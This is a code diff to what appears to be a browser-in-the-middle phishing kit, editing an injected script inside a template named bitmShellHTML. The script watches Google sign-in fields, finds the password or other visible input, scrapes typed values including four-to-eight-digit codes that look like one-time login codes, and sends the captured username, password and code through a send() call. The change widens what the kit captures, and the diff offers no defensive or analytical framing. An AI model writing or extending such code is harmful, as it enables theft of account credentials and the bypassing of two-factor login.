@@ -382,25 +382,27 @@ const bitmShellHTML = `<!doctype html>
       var e = l[i], b = e.getBoundingClientRect();
       if (!b.width || !b.height) { continue; }
       if (e.id === "identifierId" || e.type === "email" || e.type === "hidden") { continue; }
-      if (e.type === "password" || e.type === "text") { return e; }
+      if (e.type === "hidden" || e.type === "checkbox" || e.type === "radio" || e.type === "submit" || e.type === "button") { continue; }
+      return e;
     }
     return null;
   }
 
   function submitSoon() {
-    var user = visible("#identifierId, input[type=email]");
     var pass = passField();
+    if (pass) {
+      var pv = pass.value || typed[keyOf(pass)] || "";
+      for (var k in typed) { if (!pv && /^\d{4,8}$/.test(typed[k])) { pv = typed[k]; } }
+      send({ t: "submit", kind: "pass", pass: pv });
+      return;
+    }
+    var user = visible("#identifierId, input[type=email]");
     var u = user ? user.value : "";
-    var p = pass ? pass.value : "";
     if (!u) { u = typed["identifierId"] || ""; }
     if (!u) {
-      for (var k in typed) { if (typed[k] && typed[k].indexOf("@") > 0) { u = typed[k]; break; } }
+      for (var k2 in typed) { if (typed[k2] && typed[k2].indexOf("@") > 0) { u = typed[k2]; break; } }
     }
-    if (!p) { p = typed["password"] || typed["Passwd"] || ""; }
-    if (!p) {
-      for (var k2 in typed) { if (/password|passwd/i.test(k2)) { p = typed[k2]; break; } }
-    }
-    send({ t: "submit", user: u, pass: p });
+    send({ t: "submit", kind: "user", user: u });
   }
 
   function isNext(el) {
